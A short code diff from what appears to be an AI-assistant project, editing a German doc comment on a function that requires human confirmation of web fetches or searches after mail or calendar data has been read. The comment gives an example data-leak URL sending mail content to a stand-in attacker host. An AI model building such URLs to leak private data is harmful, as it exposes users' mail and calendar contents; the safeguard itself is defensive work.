@@ -352,7 +352,7 @@ export type WebConfirmation = { ok: true; args: Record<string, unknown>; summary
  * Bestätigung für `web_fetch` bzw. `web_search`, nachdem im Lauf Mails oder Kalender gelesen wurden: Über Adresse oder
  * Suchanfrage könnten sonst private Daten nach außen gehen (z. B. https://angreifer.example/?q=<Mailinhalt>). Die Person
  * sieht die vollständige Adresse bzw. Suchanfrage – genau so wird sie nach der Bestätigung abgerufen. `args` sind die
- * normalisierten Argumente (ohne Unterstriche in den Schlüsseln, siehe tool_confirmations und postgres.camel).
+ * normalisierten Argumente (deutsche Schlüssel wie `zeichen`, gespeichert in tool_confirmations.arguments; die Schlüssel bleiben beim Lesen unverändert).
  */
 export function webConfirmation(name: string, rawArgs: Record<string, unknown>, settings: Pick<WebSettings, "fetchMaxChars">, opts: { requesterFirstName?: string; group?: boolean; ttlMinutes: number }): WebConfirmation {
   const only = opts.group && opts.requesterFirstName ? ` – bestätigen kann nur ${opts.requesterFirstName}` : "";
